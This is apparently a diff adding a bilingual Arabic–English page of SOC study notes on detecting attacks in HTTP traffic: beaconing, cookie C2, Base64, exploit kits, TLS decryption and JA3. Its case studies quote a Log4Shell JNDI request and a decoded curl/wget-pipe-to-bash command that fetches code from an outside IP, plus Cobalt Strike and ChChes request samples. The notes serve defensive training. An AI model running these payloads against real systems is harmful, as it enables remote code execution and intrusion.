+<td>ممكن</td>
+<td><strong>محمي</strong></td>
+</tr>
+</tbody></table>
+<h3>الـ Perfect Forward Secrecy مشكلة ليه؟</h3>
+<pre><code class="language-mermaid">flowchart TD
+    A[TLS 1.2] --&gt; B[Shared Private Key]
+    B --&gt; C[Passive Decryption Possible]
+    
+    D[TLS 1.3] --&gt; E[Ephemeral Key per Session]
+    E --&gt; F[Passive Decryption Impossible]
+    F --&gt; G[Must have inline decryption device]
+</code></pre>
+<blockquote>
+<p>[!WARNING]
+مع الـ Encrypted Client Hello (ECH) القادم، حتى معرفة الـ Domain اللي الـ User بيتصل بيه هتختفي. التخطيط مطلوب <strong>دلوقتي</strong> لمستقبل الـ Network Monitoring.</p>
+</blockquote>
+<hr>
+<h2>Case Studies: Malicious or Benign?</h2>
+<h3>Case 1: Log4Shell Attack (CVE-2021-44228)</h3>
+<p><strong>الـ Request:</strong></p>
+<pre><code class="language-http">GET /${jndi:ldap://45.155.205.233:12344/a} HTTP/1.1
+User-Agent: ${jndi:ldap://...}
+Referer: ${jndi:ldap://...}
+</code></pre>
+<p><strong>التحليل:</strong></p>
+<ul>
+<li>الـ URL والـ User-Agent والـ Referer كلهم فيهم <code>jndi:ldap://</code></li>
+<li>ده محاولة Exploit للـ Apache Log4j vulnerability</li>
+<li>فيه Base64 encoded commands:</li>
+</ul>
+<pre><code class="language-bash">(curl -s 45.155.205.233:5874/victim_ip||wget -q -O- 45.155.205.233:5874/victim_ip)|bash
+</code></pre>
+<p><strong>الحكم: ⛔ MALICIOUS</strong></p>
+<hr>
+<h3>Case 2: Dynamic DNS Redirect Chain</h3>
+<p><strong>الـ Request:</strong></p>
+<pre><code class="language-http">GET /[encoded_path] HTTP/1.1
+Host: download2.go.dyns.org
+Referer: http://fiscal.servebbs.com
+</code></pre>
+<p><strong>التحليل:</strong></p>
+<ul>
+<li>الـ Referer هو Dynamic DNS domain (servebbs.com)</li>
+<li>الـ Host كمان Dynamic DNS (dyns.org)</li>
+<li>الـ Path مشفر بـ URL encoding</li>
+<li>النتيجة: Redirect لـ <code>fiscal.homelinux.com/Nota.zip</code> - Dynamic DNS تالت!</li>
+</ul>
+<p><strong>الحكم: ⛔ MALICIOUS — Phishing download chain</strong></p>
+<blockquote>
+<p>[!TIP]
+كن دايماً منتبه لـ Dynamic DNS domains زي: servebbs.com, dyns.org, homelinux.com, dyndns.org. دي كتير بتتستخدم في الهجمات.</p>
+</blockquote>
+<hr>
+<h3>Case 3: Cobalt Strike BEACON</h3>
+<p><strong>الـ Request:</strong></p>
+<pre><code class="language-http">GET /jquery-3.3.1.min.js HTTP/1.1
+Host: klycnmik.com
+Cookie: [encrypted C2 data]
+</code></pre>
+<p><strong>التحليل:</strong></p>
+<ul>
+<li>بيطلب jQuery بشكل متكرر من Domain غريب</li>
+<li>الـ Traffic مش على HTTPS</li>
+<li>الـ Cookie بتحتوي على Encrypted C2 data</li>
+<li>الـ Domain مش معروف ولا موثوق</li>
+</ul>
+<p><strong>الحكم: ⛔ MALICIOUS — Cobalt Strike BEACON</strong></p>
+<blockquote>
+<p>[!NOTE]
+الـ Cobalt Strike BEACON ممكن يتنكر في أي شكل. لو شفت jQuery أو ملفات مشهورة بتتحمل من Domain غريب بشكل متكرر — ابحث أكتر.</p>
+</blockquote>
+<hr>
+<h2>Summary</h2>
+<h3>النقاط الأساسية</h3>
+<ul>
+<li><strong>HTTP بيستخدم في كل مراحل الهجوم</strong> — من الـ Delivery للـ Exfiltration</li>
+<li><strong>ابدأ بالأوتوماتيكي ثم الـ Manual</strong> — وفر وقتك للحالات الصعبة</li>
+<li><strong>Safe Domain لا يعني Safe URL</strong> — الـ Reputation check على الـ URL مش الـ Domain بس</li>
+<li><strong>الـ User-Agent قابل للتزوير</strong> — لكن غالباً بيفضح الـ Malware</li>
+<li><strong>الـ Cookie ممكن يكون C2 Channel</strong> — ابص عليه كويس</li>
+<li><strong>Base64 مش Encryption</strong> — حاول تعمله Decode دايماً</li>
+<li><strong>Beaconing = Repeated Periodic Requests</strong> — استخدم RITA أو SIEM Rules للكشف</li>
+<li><strong>Naked IP في الـ Host Header = Red Flag</strong></li>
+<li><strong>TLS Decryption ضروري</strong> للـ Full Visibility</li>
+<li><strong>JA3 يساعدك حتى بدون Decryption</strong></li>
+<li><strong>TLS 1.3 وـ ECH هيعوروا الـ Visibility</strong> — تخطط مبكر</li>
+</ul>
+</div>
+      <section class="prose" lang="en" dir="ltr"><h2>English version</h2><blockquote>
+<p><strong>Goal of this section:</strong>
+You&#39;ll understand how attackers use HTTP in every stage of an attack, and how to analyze HTTP traffic to detect attacks. You&#39;ll learn to use automated tools and manual analysis, and understand HTTPS and its challenges in the SOC.</p>
+</blockquote>
+<hr>
+
+<hr>
+<h2>Introduction</h2>
+<p>HTTP is the most widely used protocol on the internet, and that&#39;s exactly what makes it the most widely used by attackers too. Because HTTP traffic is almost always allowed on any network, the attacker hides inside normal traffic.</p>
+<p>As a Blue Team Analyst, you need to know:</p>
+<ul>
+<li>How attackers use HTTP in every stage of an attack</li>
+<li>How to analyze HTTP quickly and correctly</li>
+<li>Which tools are available for automated and manual analysis</li>
+</ul>
+<hr>
+<h2>HTTP in the Cyber Kill Chain</h2>
+<p>Attackers use HTTP in almost <strong>every stage</strong> of an attack:</p>
+<pre><code class="language-mermaid">flowchart TD
+    A[Deliver / Exploit] --&gt; B[Exploit Kits and Phishing and Fake Updates]
+    C[Installation] --&gt; D[Malicious Executables and Scripts]
+    E[Command and Control] --&gt; F[Periodic GET and POST Requests]
+    G[Data Exfiltration] --&gt; H[Encoded or Encrypted Upload]
+
+    A --&gt; C
+    C --&gt; E
+    E --&gt; G
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Attack Stage</th>
+<th>Use of HTTP</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Deliver / Exploit</td>
+<td>Exploit Kits, Phishing sites, Fake Updates</td>
+</tr>
+<tr>
+<td>Installation</td>
+<td>Downloading malware over HTTP</td>
+</tr>
+<tr>
+<td>Command and Control</td>
+<td>Malware sends GET/POST requests periodically</td>
+</tr>
+<tr>
+<td>Data Exfiltration</td>
+<td>Uploading encrypted or encoded data</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!IMPORTANT]
+HTTP is used in almost every stage of the Cyber Kill Chain, which makes it a key thing for a SOC Analyst to understand well.</p>
+</blockquote>
+<hr>
+<h2>HTTP Analysis Methods</h2>
+<p>There are two approaches to analysis. The automated approach is faster, but the manual one is more accurate:</p>
+<pre><code class="language-mermaid">flowchart TD
+    A[HTTP Alert or Suspicious URL] --&gt; B{Automated Methods}
+    B --&gt; C[URL Reputation Check]
+    B --&gt; D[Screenshot Tool]
+    B --&gt; E[Sandboxing]
+    B --&gt; F{Got an Answer?}
+    F --&gt;|Yes| G[Done]
+    F --&gt;|No| H[Manual Methods]
+    H --&gt; I[Header Analysis]
+    H --&gt; J[Content Analysis]
+    H --&gt; K[File Extraction]
+    H --&gt; L[Anomaly Hunting]
+</code></pre>
+<blockquote>
+<p>[!TIP]
+Always start with the fastest option. If the URL reputation check gives you a result, you don&#39;t need to go into manual analysis. Save your time for the hard cases.</p>
+</blockquote>
+<hr>
+<h2>URL Reputation Checks</h2>
+<p>This is the simplest and fastest thing to do when you see a suspicious URL:</p>
+<h3>What Happens?</h3>
+<ul>
+<li>You submit the URL to a specialized site</li>
+<li>The site tells you whether the URL is known to be malicious</li>
+<li><strong>But a negative result doesn&#39;t mean the URL is safe!</strong></li>
+</ul>
+<h3>A Very Important Point</h3>
+<blockquote>
+<p>[!WARNING]
+<strong>A Safe Domain Does Not Mean a Safe URL!</strong>
+You can have a malicious URL on a well-known, safe domain, such as:</p>
+<ul>
+<li>A hacked WordPress blog</li>
+<li>A malware file uploaded to Dropbox</li>
+<li>A watering hole attack on a real company&#39;s website</li>
+</ul>
+</blockquote>
+<h3>Illustrative Example</h3>
+<pre><code>Domain: dropbox.com         --&gt; Reputation: GOOD
+URL: dropbox.com/s/xyz/virus.exe --&gt; Could be EVIL
+</code></pre>
+<hr>
+<h2>Screenshot Tools for Phishing</h2>
+<p>When you need to look at a phishing site, don&#39;t open it directly. Use tools that take a screenshot for you:</p>
+<table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Description</th>
+<th>Does It Share the Link?</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>urlscan.io</strong></td>
+<td>Full details of all network transactions</td>
+<td>Yes</td>
+</tr>
+<tr>
+<td><strong>page2images.com</strong></td>
+<td>Simple, fast screenshot</td>
+<td>No</td>
+</tr>
+<tr>
+<td><strong>phishtank.com</strong></td>
+<td>Community voting on phishing sites</td>
+<td>Yes</td>
+</tr>
+<tr>
+<td><strong>hybrid-analysis.com</strong></td>
+<td>Screenshot + full sandbox analysis</td>
+<td>Yes</td>
+</tr>
+<tr>
+<td><strong>URLQuery.net</strong></td>
+<td>Screenshot + IDS rule checks</td>
+<td>Yes</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!WARNING]
+If the case is sensitive and you don&#39;t want anyone to know you&#39;re investigating, use only <strong>page2images.com</strong>, because it doesn&#39;t save the links.</p>
+</blockquote>
+<hr>
+<h2>Sandboxing</h2>
+<p>When the URL reputation check isn&#39;t enough, you use <strong>Sandboxing</strong>: you let a virtual machine open the URL while you watch:</p>
+<pre><code class="language-mermaid">sequenceDiagram
+    participant A as Analyst
+    participant S as Sandbox Service
+    participant T as Target Website
+
+    A-&gt;&gt;S: Submit suspicious URL
+    S-&gt;&gt;T: Visit URL in Virtual Machine
+    T-&gt;&gt;S: Return malicious content
+    S-&gt;&gt;A: Full report (Screenshot, PCAP, IDS Alerts, Files)
+</code></pre>
+<h3>Tool Comparison</h3>
+<table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Level</th>
+<th>Best For</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>urlscan.io</strong></td>
+<td>Beginner</td>
+<td>Network-centric analysis</td>
+</tr>
+<tr>
+<td><strong>hybrid-analysis.com</strong></td>
+<td>Advanced</td>
+<td>Malware behavior on host</td>
+</tr>
+<tr>
+<td><strong>any.run</strong></td>
+<td>Advanced</td>
+<td>Interactive analysis</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!NOTE]
+A sandbox doesn&#39;t just give you a screenshot. It gives you a PCAP, IDS alerts, MITRE ATT&amp;CK hits, and sometimes the files that were downloaded.</p>
+</blockquote>
+<hr>
+<h2>Manual Header Analysis</h2>
+<p>When the automated tools aren&#39;t enough, you start examining the headers by hand. Here&#39;s what to look at:</p>
+<pre><code class="language-mermaid">mindmap
+    root((HTTP Header Analysis))
+        Host Header
+            Domain Reputation
+            IP vs Hostname
+        User-Agent
+            Known Software?
+            OS Match?
+            Version Current?
+        Path / URL
+            Random characters?
+            Encoded parameters?
+            Non-standard port?
+        Body Content
+            Base64 encoded?
+            Unnecessary encoding?
+        Cookie Header
+            Hidden C2 data?
+</code></pre>
+<h3>Questions to Ask About Each Header</h3>
+<table>
+<thead>
+<tr>
+<th>Header</th>
+<th>The Question to Ask</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>Host</code></td>
+<td>Is the domain known? Is there an IP instead of a hostname?</td>
+</tr>
+<tr>
+<td><code>User-Agent</code></td>
+<td>Does it match the environment? Is the version very old?</td>
+</tr>
+<tr>
+<td><code>Path</code></td>
+<td>Does it contain random characters? Is there any encoding?</td>
+</tr>
+<tr>
+<td><code>Cookie</code></td>
+<td>Does it contain unusual encrypted data?</td>
+</tr>
+<tr>
+<td><code>Content-Type</code></td>
+<td>Does it actually match the body content?</td>
+</tr>
+</tbody></table>
+<hr>
+<h2>User-Agent Analysis</h2>
+<p>The User-Agent is an optional field written by the program itself, which means it&#39;s easy to forge.</p>
+<h3>Why Does Malware Show Up in the User-Agent?</h3>
+<ol>
+<li><strong>A lot of malware doesn&#39;t bother creating a realistic User-Agent</strong>, so you see strange or empty values</li>
+<li><strong>Some malware mimics a fixed User-Agent</strong>, such as Chrome 95.0, and when the environment gets updated, it doesn&#39;t</li>
+<li><strong>The OS may not match</strong>, such as a Linux User-Agent on a network that only has Windows</li>
+</ol>
+<h3>Anatomy of a Real User-Agent</h3>
+<pre><code>Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:97.0) Gecko/20100101 Firefox/97.0
+</code></pre>
+<table>
+<thead>
+<tr>
+<th>Part</th>
+<th>Meaning</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>Mozilla/5.0</code></td>
+<td>Almost every browser starts with it, for historical reasons</td>
+</tr>
+<tr>
+<td><code>Windows NT 10.0; Win64; x64</code></td>
+<td>The OS is 64-bit Windows 10</td>
+</tr>
+<tr>
+<td><code>rv:97.0</code></td>
+<td>The browser engine version</td>
+</tr>
+<tr>
+<td><code>Gecko/20100101</code></td>
+<td>The name of the rendering engine (Firefox)</td>
+</tr>
+<tr>
+<td><code>Firefox/97.0</code></td>
+<td>The browser name and version</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!TIP]
+Run a <strong>Frequency Analysis</strong> on all the User-Agents on the network. The odd one that keeps repeating is the suspicious one.</p>
+</blockquote>
+<blockquote>
+<p>[!WARNING]
+If you see just <code>Mozilla</code> without <code>5.0</code>, that&#39;s suspicious. If you see something that doesn&#39;t start with <code>Mozilla</code> at all, it&#39;s most likely not a browser and could be malware.</p>
+</blockquote>
+<hr>
+<h2>Cookies as an Attack Vector</h2>
+<p>The Cookie header is one of the clever places attackers hide Command and Control data, because:</p>
+<ul>
+<li>Most logs don&#39;t record cookie contents in detail</li>
+<li>It looks normal in any HTTP request</li>
+<li>It has enough room to carry data</li>
+</ul>
+<h3>Real-World Example: ChChes Malware</h3>
+<pre><code class="language-http">GET /X4iBJjp/MtD1xyoJMQ.htm HTTP/1.1
+Cookie: uHa5=kXFGd3JqQHMfnMbi9mFZAJHCGja0ZLs%3D;KQ=yt%2Fe...
+Host: kawasaki.unhamj.com
+</code></pre>
+<p>The cookie here contains Base64-encoded C2 data.</p>
+<h3>Real-World Example: NotPetya Malware</h3>
+<p>NotPetya&#39;s cookie contained <code>un=Admin</code>, meaning the malware was telling the C2 server that it was running with admin privileges!</p>
+<blockquote>
+<p>[!WARNING]
+If you see a cookie with Base64 content going to a strange domain, that&#39;s a very big red flag.</p>
+</blockquote>
+<hr>
+<h2>Base64 Encoding</h2>
+<h3>What Is Base64?</h3>
+<p>Base64 is a way of converting any bytes into printable ASCII characters. The idea:</p>
+<pre><code class="language-mermaid">flowchart LR
+    A[8-bit bytes] --&gt; B[Split into 6-bit groups]
+    B --&gt; C[Map to Base64 charset]
+    C --&gt; D[A-Z, a-z, 0-9, +, /]
+    D --&gt; E[Pad with = if needed]
+</code></pre>
+<h3>How Can You Tell a String Is Base64?</h3>
+<ul>
+<li>It contains: <code>A-Z</code>, <code>a-z</code>, <code>0-9</code>, <code>+</code>, <code>/</code>, <code>=</code></li>
+<li>It often ends with <code>=</code> or <code>==</code></li>
+<li>Its length is a multiple of 4</li>
+</ul>
+<h3>Example</h3>
+<pre><code>Original text: Hello
+Base64: SGVsbG8=
+</code></pre>
+<h3>Why Does Malware Use Base64?</h3>
+<ol>
+<li>To evade signature-based detection</li>
+<li>To hide the content of the data being transferred</li>
+<li>It isn&#39;t encryption, but it complicates quick analysis</li>
+</ol>
+<blockquote>
+<p>[!IMPORTANT]
+Base64 is not encryption! You can decode it easily. If you see Base64 somewhere unexpected, try decoding it and see what&#39;s inside.</p>
+</blockquote>
+<h3>Tools</h3>
+<pre><code class="language-bash"># Linux command line
+echo &quot;SGVsbG8=&quot; | base64 -d
+
+# CyberChef online tool - easier and faster
+</code></pre>
+<h3>Examples of APT Malware That Uses Base64</h3>
+<table>
+<thead>
+<tr>
+<th>Malware</th>
+<th>Where Is the Base64?</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>APT19</td>
+<td>In the Cookie header with a GET request</td>
+</tr>
+<tr>
+<td>Ixshe</td>
+<td>In the body with a POST request</td>
+</tr>
+<tr>
+<td>ChChes</td>
+<td>In the cookie as a C2 channel</td>
+</tr>
+</tbody></table>
+<hr>
+<h2>File Extraction from the PCAP</h2>
+<p>When you see that someone downloaded a suspicious file, you can extract it from the PCAP and analyze it:</p>
+<h3>In Wireshark</h3>
+<pre><code>File &gt; Export Objects &gt; HTTP
+</code></pre>
+<p>Then choose the file you want and save it.</p>
+<blockquote>
+<p>[!WARNING]
+<strong>A very important rule:</strong> If the file is a Windows executable, extract it on a Linux machine only. Don&#39;t open it on Windows, so you don&#39;t infect yourself by accident!</p>
+</blockquote>
+<h3>Dangerous Files to Handle with Care</h3>
+<table>
+<thead>
+<tr>
+<th>Type</th>
+<th>Extension</th>
+<th>Risk</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Windows Executable</td>
+<td>.exe, .dll, .scr</td>
+<td>Can run with a double-click</td>
+</tr>
+<tr>
+<td>Scripts</td>
+<td>.js, .vbs, .ps1</td>
+<td>Windows may run them</td>
+</tr>
+<tr>
+<td>Office files</td>
+<td>.doc, .docm</td>
+<td>May contain macros</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!NOTE]
+Extracting files from HTTP/2 isn&#39;t possible the same way; you have to do manual carving from the DATA frames.</p>
+</blockquote>
+<hr>
+<h2>High Frequency Beaconing</h2>
+<p>Malware that uses HTTP for C2 has to &quot;check in&quot; with the C2 server regularly:</p>
+<pre><code class="language-mermaid">sequenceDiagram
+    participant M as Infected Machine
+    participant C as C2 Server
+
+    M-&gt;&gt;C: GET /check HTTP/1.1
+    C-&gt;&gt;M: 200 OK (No commands)
+    Note over M,C: 30 seconds later
+    M-&gt;&gt;C: GET /check HTTP/1.1
+    C-&gt;&gt;M: 200 OK (Execute this command)
+    Note over M,C: 30 seconds later
+    M-&gt;&gt;C: POST /data - Exfil data
+</code></pre>
+<h3>Signs of Beaconing</h3>
+<ul>
+<li><strong>High Volume:</strong> More than 100 POSTs per hour to a strange domain</li>
+<li><strong>Periodic:</strong> Requests arrive at a fixed interval</li>
+<li><strong>New/Untrusted Domain:</strong> Not in the Top 1000 Sites</li>
+<li><strong>POST to Root:</strong> <code>POST /</code> instead of <code>POST /api/endpoint</code></li>
+</ul>
+<h3>Detection Tools</h3>
+<table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Function</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>RITA</strong> (Black Hills)</td>
+<td>Detects periodic signals even when the interval is long</td>
+</tr>
+<tr>
+<td><strong>SIEM Rules</strong></td>
+<td>A rule such as &quot;Alert if more than 100 POSTs go to non-Top-1000 sites in one hour&quot;</td>
+</tr>
+<tr>
+<td><strong>Zeek</strong></td>
+<td>Generates <code>conn.log</code>, which helps with pattern analysis</td>
+</tr>
+</tbody></table>
+<hr>
+<h2>Naked IP Address</h2>
+<p>When malware connects directly to an IP without a hostname, that&#39;s a red flag:</p>
+<pre><code class="language-http">POST / HTTP/1.1
+Host: 45.155.205.233
+Content-Type: application/x-www-form-urlencoded
+
+data=base64encodedstuff
+</code></pre>
+<h3>Why Is This Suspicious?</h3>
+<ul>
+<li>Most real applications use hostnames</li>
+<li>C2 servers often use IPs directly</li>
+<li><code>POST to /</code> with no path or script is not normal</li>
+</ul>
+<blockquote>
+<p>[!WARNING]
+<strong>Two signs in one:</strong> An IP instead of a hostname + a POST directly to <code>/</code> = a very high likelihood of C2.</p>
+</blockquote>
+<hr>
+<h2>Exploit Kits</h2>
+<h3>What Is an Exploit Kit?</h3>
+<p>It&#39;s an automated system designed to infect a user simply by visiting a certain site, without any interaction from them!</p>
+<pre><code class="language-mermaid">flowchart TD
+    A[User visits compromised site] --&gt; B[Malicious redirect injected]
+    B --&gt; C[Exploit Kit Server]
+    C --&gt; D[EK scans browser and plugins]
+    D --&gt; E{Vulnerability found?}
+    E --&gt;|Yes| F[Deliver custom exploit and payload]
+    E --&gt;|No| G[No infection]
+    F --&gt; H[User is compromised]
+</code></pre>
+<h3>How Does an Exploit Kit Work?</h3>
+<ol>
+<li>The attacker hacks a legitimate site or pays for malvertising</li>
+<li>The user visits the site</li>
+<li>The EK scans the browser and plugins</li>
+<li>It picks the right exploit for the victim</li>
+<li>It sends a customized payload</li>
+</ol>
+<h3>Signs of an Exploit Kit in the Traffic</h3>
+<table>
+<thead>
+<tr>
+<th>Sign</th>
+<th>Explanation</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>New, unknown domains</td>
+<td>The EK uses fresh domains</td>
+</tr>
+<tr>
+<td>Random subdomains</td>
+<td>Evading signatures</td>
+</tr>
+<tr>
+<td>Long, encoded URLs</td>
+<td>Hiding the parameters</td>
+</tr>
+<tr>
+<td>Heavily obfuscated JavaScript</td>
+<td>Anti-reversing</td>
+</tr>
+<tr>
+<td>An .exe file at the end of the chain</td>
+<td>The payload has arrived</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!NOTE]
+The good news: exploit kits have declined a lot in recent years because of the decline of Flash and Java and improvements in browsers. But they still exist!</p>
+</blockquote>
+<hr>
+<h2>HTTPS and Its Challenges</h2>
+<h3>The Problem</h3>
+<p>HTTPS is great for personal security, but it&#39;s a big problem for the Blue Team:</p>
+<pre><code class="language-mermaid">flowchart LR
+    A[Encrypted HTTPS Traffic] --&gt; B{Can we see it?}
+    B --&gt;|Without Decryption| C[Only IP, Port, Certificate]
+    B --&gt;|With Decryption| D[Full HTTP content visible]
+    C --&gt; E[Very limited detection]
+    D --&gt; F[Full analysis possible]
+</code></pre>
+<h3>What Can You See Without Decryption?</h3>
+<table>
+<thead>
+<tr>
+<th>Layer</th>
+<th>Available Information</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>IP Layer</td>
+<td>Destination IP, ASN, GeoIP</td>
+</tr>
+<tr>
+<td>TCP Layer</td>
+<td>Port number (suspicious if not 443)</td>
+</tr>
+<tr>
+<td>Session Layer</td>
+<td>Certificate details (Subject, Issuer)</td>
+</tr>
+<tr>
+<td>Application Layer</td>
+<td><strong>Nothing</strong>; it&#39;s all encrypted</td>
+</tr>
+</tbody></table>
+<blockquote>
+<p>[!WARNING]
+TLS 1.3 is here, and it encrypts even the certificate exchange. With the arrival of Encrypted Client Hello (ECH), you&#39;ll lose even the ability to know which domain the user is visiting!</p>
+</blockquote>
+<hr>
+<h2>TLS Decryption</h2>
+<h3>How Does TLS Decryption Work?</h3>
+<p>It&#39;s a type of man-in-the-middle that the organization performs officially:</p>
+<pre><code class="language-mermaid">sequenceDiagram
+    participant C as Client Browser
+    participant D as Decryption Device
+    participant W as Web Server
+
+    C-&gt;&gt;D: HTTPS Connection (Org-signed cert)
+    D-&gt;&gt;W: HTTPS Connection (Original cert)
+    Note over D: Decrypts traffic
+    Note over D: Logs and scans
+    D-&gt;&gt;C: Re-encrypts and forwards
+</code></pre>
+<h3>Requirements</h3>
+<ol>
+<li>The organization creates its own <strong>Root CA</strong></li>
+<li>The Root CA certificate is installed on every client</li>
+<li>The decryption device generates certificates for each site on the fly</li>
+<li>The browser accepts the certificate because it trusts the Root CA</li>
+</ol>
+<blockquote>
+<p>[!IMPORTANT]
+Without TLS decryption, you&#39;ll be blind to most modern HTTP traffic. Investing in TLS inspection is essential for the SOC.</p>
+</blockquote>
+<hr>
+<h2>JA3 and TLS Fingerprinting</h2>
+<h3>The Clever Idea</h3>
+<p>Every program connects over TLS in a slightly different way: the ciphers it supports, the extensions, and so on. We can fingerprint each program based on that!</p>
+<pre><code class="language-mermaid">flowchart TD
+    A[Client Hello TLS Packet] --&gt; B[Extract Fields]
+    B --&gt; C[TLS Version]
+    B --&gt; D[Cipher Suites]
+    B --&gt; E[Extensions]
+    B --&gt; F[Elliptic Curves]
+    C --&gt; G[Concatenate all fields]
+    D --&gt; G
+    E --&gt; G
+    F --&gt; G
+    G --&gt; H[MD5 Hash = JA3 Fingerprint]
+</code></pre>
+<h3>JA3 vs JA3S vs JARM</h3>
+<table>
+<thead>
+<tr>
+<th>Type</th>
+<th>Built From</th>
+<th>Represents</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>JA3</strong></td>
+<td>ClientHello</td>
+<td>A fingerprint of the client (browser or malware)</td>
+</tr>
+<tr>
+<td><strong>JA3S</strong></td>
+<td>ServerHello</td>
+<td>A fingerprint of the server</td>
+</tr>
+<tr>
+<td><strong>JARM</strong></td>
+<td>Active probing</td>
+<td>A fingerprint of the C2 server, obtained actively</td>
+</tr>
+</tbody></table>
+<h3>Example</h3>
+<pre><code>Firefox 95 on Windows 10:
+JA3 Hash = bd50e49d418ed1777b9a410d614440c4
+</code></pre>
+<p>If you see a JA3 hash that&#39;s unknown or matches known malware, that&#39;s a red flag, even without seeing the content of the traffic!</p>
+<blockquote>
+<p>[!TIP]
+Tools such as <strong>Zeek</strong> calculate JA3 and JA3S automatically for every connection. Feed them into the SIEM and look for anomalies.</p>
+</blockquote>
+<hr>
+<h2>TLS 1.3 and the New Problems</h2>
+<h3>The Big Changes in TLS 1.3</h3>
+<table>
+<thead>
+<tr>
+<th>Feature</th>
+<th>TLS 1.2</th>
+<th>TLS 1.3</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Certificate Exchange</td>
+<td>Plaintext</td>
+<td><strong>Encrypted</strong></td>
+</tr>
+<tr>
+<td>SNI Field</td>
+<td>Plaintext</td>
+<td>To be encrypted with ECH in the future</td>
+</tr>
+<tr>
+<td>Perfect Forward Secrecy</td>
+<td>Optional</td>
+<td><strong>Mandatory</strong></td>
+</tr>
+<tr>
+<td>Passive Decryption</td>
+<td>Possible with the private key</td>
+<td><strong>Impossible</strong></td>
+</tr>
+<tr>
+<td>Downgrade Attack</td>
+<td>Possible</td>
+<td><strong>Protected</strong></td>
+</tr>
+</tbody></table>
+<h3>Why Is Perfect Forward Secrecy a Problem?</h3>
+<pre><code class="language-mermaid">flowchart TD
+    A[TLS 1.2] --&gt; B[Shared Private Key]
+    B --&gt; C[Passive Decryption Possible]
+    
+    D[TLS 1.3] --&gt; E[Ephemeral Key per Session]
+    E --&gt; F[Passive Decryption Impossible]
+    F --&gt; G[Must have inline decryption device]
+</code></pre>
+<blockquote>
+<p>[!WARNING]
+With the upcoming Encrypted Client Hello (ECH), even knowing which domain the user is connecting to will disappear. Planning is needed <strong>now</strong> for the future of network monitoring.</p>
+</blockquote>
+<hr>
+<h2>Case Studies: Malicious or Benign?</h2>
+<h3>Case 1: Log4Shell Attack (CVE-2021-44228)</h3>
+<p><strong>The Request:</strong></p>
+<pre><code class="language-http">GET /${jndi:ldap://45.155.205.233:12344/a} HTTP/1.1
+User-Agent: ${jndi:ldap://...}
+Referer: ${jndi:ldap://...}
+</code></pre>
+<p><strong>Analysis:</strong></p>
+<ul>
+<li>The URL, User-Agent, and Referer all contain <code>jndi:ldap://</code></li>
+<li>This is an exploit attempt against the Apache Log4j vulnerability</li>
+<li>It contains Base64-encoded commands:</li>
+</ul>
+<pre><code class="language-bash">(curl -s 45.155.205.233:5874/victim_ip||wget -q -O- 45.155.205.233:5874/victim_ip)|bash
+</code></pre>
+<p><strong>Verdict: ⛔ MALICIOUS</strong></p>
+<hr>
+<h3>Case 2: Dynamic DNS Redirect Chain</h3>
+<p><strong>The Request:</strong></p>
+<pre><code class="language-http">GET /[encoded_path] HTTP/1.1
+Host: download2.go.dyns.org
+Referer: http://fiscal.servebbs.com
+</code></pre>
+<p><strong>Analysis:</strong></p>
+<ul>
+<li>The Referer is a Dynamic DNS domain (servebbs.com)</li>
+<li>The Host is also Dynamic DNS (dyns.org)</li>
+<li>The path is obfuscated with URL encoding</li>
+<li>The result: a redirect to <code>fiscal.homelinux.com/Nota.zip</code>, a third Dynamic DNS domain!</li>
+</ul>
+<p><strong>Verdict: ⛔ MALICIOUS — Phishing download chain</strong></p>
+<blockquote>
+<p>[!TIP]
+Always watch out for Dynamic DNS domains such as servebbs.com, dyns.org, homelinux.com, and dyndns.org. They are frequently used in attacks.</p>
+</blockquote>
+<hr>
+<h3>Case 3: Cobalt Strike BEACON</h3>
+<p><strong>The Request:</strong></p>
+<pre><code class="language-http">GET /jquery-3.3.1.min.js HTTP/1.1
+Host: klycnmik.com
+Cookie: [encrypted C2 data]
+</code></pre>
+<p><strong>Analysis:</strong></p>
+<ul>
+<li>It repeatedly requests jQuery from a strange domain</li>
+<li>The traffic isn&#39;t over HTTPS</li>
+<li>The cookie contains encrypted C2 data</li>
+<li>The domain is neither known nor trusted</li>
+</ul>
+<p><strong>Verdict: ⛔ MALICIOUS — Cobalt Strike BEACON</strong></p>
+<blockquote>
+<p>[!NOTE]
+Cobalt Strike BEACON can disguise itself in any form. If you see jQuery or other popular files being downloaded repeatedly from a strange domain, dig deeper.</p>
+</blockquote>
+<hr>
+<h2>Summary</h2>
+<h3>Key Points</h3>
+<ul>
+<li><strong>HTTP is used in every stage of an attack</strong>, from delivery to exfiltration</li>
+<li><strong>Start with automated, then manual</strong>: save your time for the hard cases</li>
+<li><strong>A safe domain does not mean a safe URL</strong>: run the reputation check on the URL, not just the domain</li>
+<li><strong>The User-Agent can be forged</strong>, but it often gives malware away</li>
+<li><strong>The cookie can be a C2 channel</strong>: look at it carefully</li>
+<li><strong>Base64 is not encryption</strong>: always try to decode it</li>
+<li><strong>Beaconing = Repeated Periodic Requests</strong>: use RITA or SIEM rules to detect it</li>
+<li><strong>A naked IP in the Host header = Red Flag</strong></li>
+<li><strong>TLS decryption is essential</strong> for full visibility</li>
+<li><strong>JA3 helps you even without decryption</strong></li>
+<li><strong>TLS 1.3 and ECH will reduce visibility</strong>: plan early</li>
+</ul>
+</section>
+      <nav class="pager" aria-label="Previous and next note">
+        <a class="prev" href="notes/sec450/understanding-dns/"><small>Previous</small>Understanding DNS</a>
